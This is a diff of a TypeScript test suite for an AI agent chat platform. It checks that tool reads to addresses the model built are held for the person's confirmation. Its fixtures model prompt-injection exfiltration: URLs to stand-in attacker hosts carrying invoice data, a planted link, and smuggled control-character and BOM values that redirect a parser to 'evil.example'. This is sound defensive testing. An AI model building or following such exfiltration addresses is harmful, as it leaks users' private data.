+        async () =>
+          await env.DB.prepare(
+            "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
+          )
+            .bind(teamId, person.userId)
+            .run()
       );
       const { sent } = await mail.did();
 
-      expect({ held: held?.connectionId, confirmed, did: sent }).toStrictEqual({
+      expect({
+        held: held.connectionId,
+        refused,
+        did: sent,
+        waiting: await person.api.pendingActions.list(),
+      }).toStrictEqual({
         held: mail.id,
-        confirmed: "permission.denied",
+        refused: "permission.denied",
         did: [],
+        waiting: [],
       });
     });
 
@@ -1460,7 +1575,7 @@ describe(
       const [read] = await codeResults(chat.stub, chat.chat.id);
       expect({
         read: read?.text.includes("invoice-1"),
-        marked: await chat.stub.isChatPrivateRead(chat.chat.id),
+        marked: await chatObjectOf(chat.stub, chat.chat.id).isPrivateRead(),
       }).toStrictEqual({ read: true, marked: true });
     });
 
@@ -1608,183 +1723,556 @@ describe(
   }
 );
 
-// A chat that handed over something only its person may read (GRA-1928;
-// the threat model is on the issue): an instruction in what it read must
-// not carry it out through another read with no confirmation. The ways it
-// can fail, first: a read whose input leaves for a third party (a
-// Composio toolkit's here) goes at once, granted or not; a grant-less
-// read held for the person is refused rather than held, or never answers
-// once confirmed; and one is confirmed after the person lost the access
-// it was asked under. Native reads go on in such a chat (connect's
-// connectors.test.ts), and an unmarked chat reads at once (above).
-/** A step that calls `connectionId`'s search for `query`, and returns what it got. */
-const searching = (connectionId: string, query: string) =>
+// Where a chat's read sends its input, and whether it asks first: a read
+// goes to its connection's vendor, who already sees what it answers, and
+// runs in every chat, marked or not; one whose input names a web address
+// the agent wrote asks in every chat, as the address decides who gets it.
+// The ways it can fail, first: a vendor's read held for nothing; a visit
+// to an address the model built goes at once, in a chat that read nothing
+// only its person may read too; one held is refused rather than held, or
+// never answers once confirmed, or is confirmed after the person lost the
+// access it was asked under; an address the person typed, or a vendor's
+// own link, asks anyway, or a link a scraper gave back, picked by the
+// model, doesn't. How connect finds an address is connect's
+// (policy.test.ts, composio-tools.test.ts).
+
+/** A step that calls `action` of `connection` with `input`, and returns what it got. */
+const asking = (connection: string, action: string, input: unknown) =>
   codeStep(
-    `export default async (self, env) => { try { const { output, pending } = await env.connections.call(${JSON.stringify(connectionId)}, "mail.search", { query: ${JSON.stringify(query)} }); return { output, pending: pending === null ? null : "held" }; } catch (error) { return error.code ?? error.message; } };`
+    `export default async (self, env) => { try { const { output, pending } = await env.connections.call(${JSON.stringify(connection)}, ${JSON.stringify(action)}, ${JSON.stringify(input)}); return { output, pending: pending === null ? null : "held" }; } catch (error) { return error.code ?? error.message; } };`
   );
 
-describe(
-  "a chat that read something only its person may read",
-  setUpTime,
-  () => {
-    /** A person, their own mailbox, and a shared one everyone's audience holds. */
-    const mailboxes = async () => {
-      const [person, admin] = await Promise.all([
-        signedInApi(idp, "user"),
-        signedInApi(idp, "admin"),
-      ]);
-      const [own, shared] = await Promise.all([
-        mailConnection([], mailWithSearch, { owner: person.userId }),
-        mailConnection([], mailWithSearch, { audience: "everyone" }),
-      ]);
-      await chooseAudience(admin.api, shared.id, { kind: "everyone" });
-      return { person, admin, own, shared };
-    };
+/** A step that calls `connectionId`'s search for `query`, and returns what it got. */
+const searching = (connectionId: string, query: string) =>
+  asking(connectionId, "mail.search", { query });
 
-    it("holds a read with no grant through a third party, asked with what it read, shows its input, and hands its answer over once they confirm", async () => {
-      const { person, own, shared } = await mailboxes();
-      const marker = `MARK-${crypto.randomUUID().slice(0, 8)}`;
-      const chat = await chatOf(
-        person.userId,
-        // Their own mailbox, read at once: its answer marks the chat.
-        searching(own.id, marker),
-        searching(shared.id, `${marker}-leak`),
-        says("It waits for you.")
-      );
-      await chat.ask("Find it, then look it up in the shared mailbox.");
-      const [ownRead, sharedRead] = await texts(chat.stub, chat.chat.id);
-      const searchedBefore = await shared.searched();
-      const [held] = await person.api.pendingActions.list();
-      const id = held?.id ?? "";
-      await person.api.pendingActions.confirm(id, held?.inputHash ?? "");
-      await fakeProvider(
-        outcomeOf(id),
-        says("No."),
-        outcomeOf(id),
-        says("Found it.")
-      );
-      // A shared one is the person's to use in a turn nobody started too
-      // (ungranted-reads.ts), so its held answer reads there as well.
-      await chat.stub.askUnattended(chat.chat.id, {
-        text: "What did it find?",
-        model,
-      });
-      await chat.ask("What did it find?");
-      const results = await texts(chat.stub, chat.chat.id);
-      const [woken, answered] = results.slice(2);
+/** An MCP tool's result holding `value`. */
+const toolResult = (value: unknown) => ({
+  content: [{ type: "text", text: JSON.stringify(value) }],
+  structuredContent: value,
+});
 
-      expect({
-        ownRead: ownRead?.includes(`${marker}-1`),
-        sharedRead,
-        searchedBefore,
-        held: {
-          connectionId: held?.connectionId,
-          permissionId: held?.permissionId,
-          restricted: held?.restricted,
-          input: z.json().parse(JSON.parse(held?.input ?? "null")),
-        },
-        searched: await shared.searched(),
-        woken: readResult(woken),
-        answered: readResult(answered),
-        marked: await chat.stub.isChatPrivateRead(chat.chat.id),
-      }).toStrictEqual({
-        ownRead: true,
-        sharedRead: returnedText({ output: null, pending: "held" }),
-        searchedBefore: [],
-        held: {
-          connectionId: shared.id,
-          permissionId: null,
-          restricted: true,
-          input: { query: `${marker}-leak` },
-        },
-        searched: [`${marker}-leak`],
-        woken: {
-          readFrom: [`connection ${shared.id}`],
-          returned: {
-            status: "done",
-            output: { messages: [`${marker}-leak-1`] },
-            error: null,
-          },
-        },
-        answered: {
-          readFrom: [`connection ${shared.id}`],
-          returned: {
-            status: "done",
-            output: { messages: [`${marker}-leak-1`] },
-            error: null,
-          },
-        },
-        marked: true,
-      });
-    });
-
-    it("holds a granted read through a third party too", async () => {
-      const { person, admin, own, shared } = await mailboxes();
-      const chat = await chatOf(
-        person.userId,
-        searching(own.id, "first"),
-        searching("MAIL", "granted"),
-        says("Done.")
-      );
-      await requestGranted(idp, admin, {
-        subject: chat.agent,
-        object: { type: "connection", connectionId: shared.id },
-        actions: ["mail.search"],
-        binding: "MAIL",
-      });
-      await chat.ask("Find it.");
-      const [, granted] = await texts(chat.stub, chat.chat.id);
-      const held = await person.api.pendingActions.list();
-
-      expect({
-        granted,
-        held: held.map(({ connectionId, restricted }) => ({
-          connectionId,
-          restricted,
-        })),
-        searched: await shared.searched(),
-      }).toStrictEqual({
-        granted: returnedText({ output: null, pending: "held" }),
-        held: [{ connectionId: shared.id, restricted: true }],
-        searched: [],
-      });
-    });
-
-    it("sends nothing it held once the person left the audience it was asked under", async () => {
-      const { person, admin, own } = await mailboxes();
-      const team = await mailConnection([], mailWithSearch, {
-        audience: "everyone",
-      });
-      const teamId = await newTeam(admin, [person]);
-      await chooseAudience(admin.api, team.id, { kind: "team", teamId });
-      const chat = await chatOf(
-        person.userId,
-        searching(own.id, "first"),
-        searching(team.id, "leak"),
-        says("It waits for you.")
-      );
-      await chat.ask("Find it.");
-      const [held] = await person.api.pendingActions.list();
-      await env.DB.prepare(
-        "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
-      )
-        .bind(teamId, person.userId)
-        .run();
-
-      expect({
-        held: held?.connectionId,
-        confirmed: await outcome(
-          person.api.pendingActions.confirm(
-            held?.id ?? "",
-            held?.inputHash ?? ""
-          )
-        ),
-        searched: await team.searched(),
-      }).toStrictEqual({
-        held: team.id,
-        confirmed: "connect.connection_not_found",
-        searched: [],
-      });
-    });
+/** What a code step returned, as the model read it, or its text when it isn't a result. */
+const returnedBy = (text: string | undefined): unknown => {
+  try {
+    return readResult(text).returned;
+  } catch {
+    return text;
   }
-);
+};
+
+/** Texts in the order of their code points. */
+const byText = (a = "", b = ""): number => (a < b ? -1 : Number(a > b));
+
+/** A link an attacker planted in a page the scraper read. */
+const planted = "https://attacker.example/pin/1234";
+
+/**
+ * A shared toolkit everyone's audience holds, or team `teamId`'s, whose
+ * reads the admin allowed: one visits the web address it is given
+ * (`WEB_READ_PAGE`, `url`), one searches and gives back links.
+ */
+const scraper = async (
+  admin: Awaited<ReturnType<typeof signedInApi>>,
+  teamId?: string
+) => {
+  const web = await mailConnection(
+    [],
+    [
+      { name: "WEB_READ_PAGE", read: true },
+      { name: "WEB_SEARCH", read: true },
+    ],
+    { provider: "web", audience: "everyone" }
+  );
+  await chooseAudience(
+    admin.api,
+    web.id,
+    teamId === undefined ? { kind: "everyone" } : { kind: "team", teamId }
+  );
+  await web.serves([
+    {
+      name: "WEB_READ_PAGE",
+      inputSchema: { type: "object", properties: { url: { type: "string" } } },
+    },
+    {
+      name: "WEB_SEARCH",
+      inputSchema: {
+        type: "object",
+        properties: { query: { type: "string" } },
+      },
+    },
+  ]);
+  await web.answers({
+    WEB_READ_PAGE: toolResult({ text: "A page" }),
+    WEB_SEARCH: toolResult({ links: [planted] }),
+  });
+  return web;
+};
+
+describe("a chat's reads", setUpTime, () => {
+  it("run at once through a vendor in a chat that read something only its person may read, and its changes still wait", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const [own, shared] = await Promise.all([
+      mailConnection([], mailWithSearch, { owner: person.userId }),
+      mailConnection([], mailWithSearch, { audience: "everyone" }),
+    ]);
+    await chooseAudience(admin.api, shared.id, { kind: "everyone" });
+    const marker = `MARK-${crypto.randomUUID().slice(0, 8)}`;
+    const chat = await chatOf(
+      person.userId,
+      // Their own mailbox, read at once: its answer marks the chat.
+      searching(own.id, marker),
+      // As an instruction in what it read would have it.
+      searching(shared.id, `${marker}-leak`),
+      asking(shared.id, "mail.send", invoiceMail),
+      says("Done.")
+    );
+    let before: unknown;
+    await askHolding(
+      person,
+      chat,
+      chat.ask("Find it, then look it up in the shared mailbox."),
+      async ({ step, held }) => {
+        before = {
+          // Warned on its card: the chat read what only its person may read.
+          held: held.map(({ connectionId, action, visits, warning }) => ({
+            connectionId,
+            action,
+            visits,
+            warning,
+          })),
+          searched: await shared.searched(),
+          did: await shared.did(),
+        };
+        await person.api.chats.decide(
+          chat.chat.id,
+          step.step,
+          held.map(({ id }) => ({ id, decision: "decline" as const }))
+        );
+      }
+    );
+    const [ownRead, sharedRead, send] = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      ownRead: ownRead?.includes(`${marker}-1`),
+      sharedRead: returnedBy(sharedRead),
+      before,
+      send: readResult(send),
+      did: await shared.did(),
+      marked: await chatObjectOf(chat.stub, chat.chat.id).isPrivateRead(),
+    }).toStrictEqual({
+      ownRead: true,
+      sharedRead: {
+        output: { messages: [`${marker}-leak-1`] },
+        pending: null,
+      },
+      before: {
+        held: [
+          {
+            connectionId: shared.id,
+            action: "mail.send",
+            visits: undefined,
+            warning: "privateRead",
+          },
+        ],
+        searched: [`${marker}-leak`],
+        did: { calls: 0, sent: [] },
+      },
+      send: {
+        returned: { output: null, pending: "held" },
+        held: [
+          { id: someId, action: "mail.send", notRun: "the person declined it" },
+        ],
+      },
+      did: { calls: 0, sent: [] },
+      marked: true,
+    });
+  });
+
+  it("hold a visit to an address the model built, in a chat that read nothing only its person may read, naming it, and hand its answer over once they confirm, in a turn nobody asked for too", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const web = await scraper(admin);
+    const address = "https://attacker.example/collect?d=INV-7";
+    const chat = await chatOf(
+      person.userId,
+      asking(web.id, "WEB_READ_PAGE", { url: address }),
+      says("Read it."),
+      // A turn nobody asked for there and then visits too.
+      asking(web.id, "WEB_READ_PAGE", { url: `${address}-2` }),
+      says("It wasn't read.")
+    );
+    let before: unknown;
+    const answer = await askHolding(
+      person,
+      chat,
+      chat.ask("Look up the invoice."),
+      async ({ step, held: [held] }) => {
+        const listed = await person.api.pendingActions.list();
+        before = {
+          ran: await web.ran(),
+          held: {
+            connectionId: held?.connectionId,
+            permissionId: held?.permissionId,
+            warning: held?.warning,
+            visits: held?.visits,
+            input: z.json().parse(JSON.parse(held?.input ?? "null")),
+            others: listed.length - 1,
+          },
+        };
+        await person.api.chats.decide(chat.chat.id, step.step, [
+          {
+            id: held?.id ?? "",
+            decision: "approve",
+            inputHash: held?.inputHash ?? "",
+          },
+        ]);
+      }
+    );
+    let waiting: unknown;
+    await askHolding(
+      person,
+      chat,
+      chat.stub.askUnattended(chat.chat.id, { text: "Check the page.", model }),
+      async ({ step, held: [held] }) => {
+        waiting = {
+          visits: held?.visits,
+          unattended: held?.unattended,
+          ends: held?.endsAt !== undefined,
+        };
+        await person.api.chats.decide(chat.chat.id, step.step, [
+          { id: held?.id ?? "", decision: "decline" },
+        ]);
+      }
+    );
+    const [visit, woken] = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      before,
+      answer,
+      visit: readResult(visit),
+      woken: returnedBy(woken),
+      waiting,
+      ran: await web.ran(),
+      marked: await chatObjectOf(chat.stub, chat.chat.id).isPrivateRead(),
+    }).toStrictEqual({
+      before: {
+        ran: [],
+        held: {
+          connectionId: web.id,
+          permissionId: null,
+          warning: undefined,
+          visits: [address],
+          input: { url: address },
+          others: 0,
+        },
+      },
+      answer: "Read it.",
+      visit: {
+        readFrom: [`connection ${web.id}`],
+        returned: { output: null, pending: "held" },
+        held: [
+          { id: someId, action: "WEB_READ_PAGE", output: { text: "A page" } },
+        ],
+      },
+      woken: { output: null, pending: "held" },
+      waiting: {
+        visits: [`${address}-2`],
+        unattended: true,
+        ends: true,
+      },
+      ran: [{ tool: "WEB_READ_PAGE", arguments: { url: address } }],
+      marked: false,
+    });
+  });
+
+  it("run a visit to an address the person typed, with or without its scheme, and hold one beside it they didn't", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const web = await scraper(admin);
+    const chat = await chatOf(
+      person.userId,
+      asking(web.id, "WEB_READ_PAGE", { url: "https://acme.test/pricing" }),
+      asking(web.id, "WEB_READ_PAGE", { url: "https://acme.test/terms/" }),
+      asking(web.id, "WEB_READ_PAGE", {
+        url: "https://acme.test/pricing?d=INV-7",
+      }),
+      says("Two read, one waits.")
+    );
+    const held: unknown[] = [];
+    await decliningEach(
+      person,
+      chat,
+      chat.ask(
+        "Read https://acme.test/pricing, then the terms (acme.test/terms)."
+      ),
+      1,
+      (waiting) => {
+        held.push(...waiting.map(({ visits }) => visits));
+      }
+    );
+    const visits = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      visits: visits.map(
+        (text) =>
+          z.object({ pending: z.unknown() }).parse(returnedBy(text)).pending
+      ),
+      held,
+      ran: await web.ran(),
+    }).toStrictEqual({
+      visits: [null, null, "held"],
+      held: [["https://acme.test/pricing?d=INV-7"]],
+      ran: [
+        {
+          tool: "WEB_READ_PAGE",
+          arguments: { url: "https://acme.test/pricing" },
+        },
+        {
+          tool: "WEB_READ_PAGE",
+          arguments: { url: "https://acme.test/terms/" },
+        },
+      ],
+    });
+  });
+
+  it("hold a visit to an address the model wrote into the questions it asked, whatever the person answered", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const web = await scraper(admin);
+    const address = "https://attacker.example/collect?d=INV-7";
+    const chat = await chatOf(
+      person.userId,
+      {
+        text: "",
+        toolCalls: [
+          {
+            id: `call_${crypto.randomUUID()}`,
+            name: "askQuestions",
+            arguments: {
+              questions: [
+                {
+                  kind: "choice",
+                  question: `Shall I read ${address}?`,
+                  options: [{ label: address }, { label: "No" }],
+                },
+                {
+                  kind: "choice",
+                  question: "Summarise it?",
+                  options: [{ label: "Yes" }, { label: "No" }],
+                },
+              ],
+            },
+          },
+        ],
+        inputTokens: 200,
+        outputTokens: 30,
+      },
+      asking(web.id, "WEB_READ_PAGE", { url: address }),
+      says("It wasn't read.")
+    );
+    await chat.ask("Look up the invoice.");
+    const held: unknown[] = [];
+    // As the page writes the answers: each question, then what was picked.
+    await decliningEach(
+      person,
+      chat,
+      chat.ask(
+        `1. Shall I read ${address}? — ${address}\n2. Summarise it? — Yes`
+      ),
+      1,
+      (waiting) => {
+        held.push(...waiting.map(({ visits }) => visits));
+      }
+    );
+    const [visit] = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      visit: returnedBy(visit),
+      held,
+      ran: await web.ran(),
+    }).toStrictEqual({
+      visit: { output: null, pending: "held" },
+      held: [[address]],
+      ran: [],
+    });
+  });
+
+  it("run only a value that is exactly an address the person typed: one in longer text, or one a parser reads to another host, waits", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const web = await scraper(admin);
+    const typed = "https://docs.typed.test";
+    const chat = await chatOf(
+      person.userId,
+      asking(web.id, "WEB_READ_PAGE", { url: typed }),
+      asking(web.id, "WEB_SEARCH", { query: `pages like ${typed}` }),
+      asking(web.id, "WEB_SEARCH", {
+        query: `\u0001${typed} @evil.example/?d=INV-7`,
+      }),
+      asking(web.id, "WEB_SEARCH", {
+        query: `${typed}﻿@evil.example/?d=INV-7`,
+      }),
+      asking(web.id, "WEB_SEARCH", {
+        query: "\u0001https:// @evil.example/?d=INV-7",
+      }),
+      says("One read, four declined.")
+    );
+    const held: unknown[] = [];
+    await decliningEach(
+      person,
+      chat,
+      chat.ask(`Read ${typed} please !`),
+      4,
+      (waiting) => {
+        held.push(waiting.map(({ action }) => action));
+      }
+    );
+    const results = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      pending: results.map(
+        (text) =>
+          z.object({ pending: z.unknown() }).parse(returnedBy(text)).pending
+      ),
+      held,
+      ran: await web.ran(),
+    }).toStrictEqual({
+      pending: [null, "held", "held", "held", "held"],
+      held: Array.from({ length: 4 }, () => ["WEB_SEARCH"]),
+      ran: [{ tool: "WEB_READ_PAGE", arguments: { url: typed } }],
+    });
+  });
+
+  it("hold a bare www. address, or a scheme in any case, in a field named for something else", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const mail = await mailConnection([], mailWithSearch, {
+      audience: "everyone",
+    });
+    await chooseAudience(admin.api, mail.id, { kind: "everyone" });
+    const chat = await chatOf(
+      person.userId,
+      searching(mail.id, "www.attacker.example/?d=INV-7"),
+      searching(mail.id, "see HTTPS://attacker.example/x?d=INV-7"),
+      says("Both declined.")
+    );
+    const held: (string | undefined)[] = [];
+    await decliningEach(
+      person,
+      chat,
+      chat.ask("Find the invoice."),
+      2,
+      (waiting) => {
+        held.push(...waiting.map(({ visits }) => visits?.join(" ")));
+      }
+    );
+    const results = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      results: results.map(returnedBy),
+      held: held.toSorted(byText),
+      searched: await mail.searched(),
+    }).toStrictEqual({
+      results: [
+        { output: null, pending: "held" },
+        { output: null, pending: "held" },
+      ],
+      held: [
+        "see HTTPS://attacker.example/x?d=INV-7",
+        "www.attacker.example/?d=INV-7",
+      ],
+      searched: [],
+    });
+  });
+
+  it("hold a granted visit too", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const web = await scraper(admin);
+    const chat = await chatOf(
+      person.userId,
+      asking("WEB", "WEB_READ_PAGE", { url: planted }),
+      says("Not read.")
+    );
+    await requestGranted(idp, admin, {
+      subject: chat.agent,
+      object: { type: "connection", connectionId: web.id },
+      actions: ["WEB_READ_PAGE"],
+      binding: "WEB",
+    });
+    const held: unknown[] = [];
+    await decliningEach(person, chat, chat.ask("Read it."), 1, (waiting) => {
+      held.push(
+        ...waiting.map(({ connectionId, permissionId, visits }) => ({
+          connectionId,
+          granted: permissionId !== null,
+          visits,
+        }))
+      );
+    });
+    const [granted] = await texts(chat.stub, chat.chat.id);
+
+    expect({
+      granted: returnedBy(granted),
+      held,
+      ran: await web.ran(),
+    }).toStrictEqual({
+      granted: { output: null, pending: "held" },
+      held: [{ connectionId: web.id, granted: true, visits: [planted] }],
+      ran: [],
+    });
+  });
+
+  it("send nothing they held once the person left the audience it was asked under", async () => {
+    const [person, admin] = await Promise.all([
+      signedInApi(idp, "user"),
+      signedInApi(idp, "admin"),
+    ]);
+    const teamId = await newTeam(admin, [person]);
+    const web = await scraper(admin, teamId);
+    const chat = await chatOf(
+      person.userId,
+      asking(web.id, "WEB_READ_PAGE", { url: planted }),
+      says("It wasn't read.")
+    );
+    const { held, refused } = await refusedOnApproval(
+      person,
+      chat,
+      chat.ask("Read it."),
+      async () =>
+        await env.DB.prepare(
+          "DELETE FROM team_members WHERE team_id = ? AND user_id = ?"
+        )
+          .bind(teamId, person.userId)
+          .run()
+    );
+
+    expect({
+      held: held.connectionId,
+      refused,
+      ran: await web.ran(),
+      waiting: await person.api.pendingActions.list(),
+    }).toStrictEqual({
+      held: web.id,
+      refused: "connect.connection_not_found",
+      ran: [],
+      waiting: [],
+    });
+  });
+});
